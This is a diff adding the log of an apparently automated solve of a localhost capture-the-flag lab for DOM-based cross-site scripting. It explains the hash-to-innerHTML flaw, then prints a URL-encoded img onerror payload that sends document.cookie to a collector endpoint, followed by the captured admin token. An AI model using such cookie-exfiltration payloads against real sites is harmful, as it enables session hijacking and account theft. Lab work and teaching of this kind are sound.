@@ -1,0 +1,10 @@
+[*] Server response never contains our input. Read the JavaScript instead
+    script: <script>
+  // Reads the fragment (#...) which never reaches the server.
+  var name = decodeURIComponent(location.hash.slice(1)) || "guest";
+  document.getElementById("hi").innerHTML = "Welcome, " + name;
+[*] source = location.hash ; sink = innerHTML  -> <script> won't run via innerHTML, <img onerror> will
+    victim url: http://localhost:5000/dom/welcome#%3Cimg%20src%3Dx%20onerror%3D%22fetch%28%27http%3A//localhost%3A5001/collect%3Fc%3D%27%2BencodeURIComponent%28document.cookie%29%29%22%3E
+    bot: {'bot': 'visited'}
+    exfil: {'args': {'c': 'admin_token=FLAG{hash_never_reaches_the_server}'}, 'body': '', 'path': '/collect?c=admin_token%3DFLAG%7Bhash_never_reaches_the_server%7D'}
+[+] FLAG: FLAG{hash_never_reaches_the_server}
